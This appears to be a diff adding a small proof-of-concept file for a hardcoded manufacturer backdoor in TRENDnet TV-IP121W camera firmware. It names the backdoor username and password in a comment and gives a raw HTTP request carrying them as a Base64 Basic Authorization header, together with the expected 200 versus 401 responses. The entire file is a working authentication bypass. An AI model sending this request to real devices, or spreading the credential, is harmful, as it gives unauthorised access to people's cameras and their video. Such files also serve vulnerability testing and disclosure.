@@ -1,0 +1,8 @@
+# Hardcoded maker backdoor login (productmaker:ftvsbannedcode)
+# Target: TRENDnet TV-IP121W firmware 1.1.1 build 36, web port (default 80)
+# Expected: HTTP 200 (maker role authorized); without the header: 401
+
+GET /index.html HTTP/1.1
+Host: <host>
+Authorization: Basic cHJvZHVjdG1ha2VyOmZ0dnNiYW5uZWRjb2Rl
+
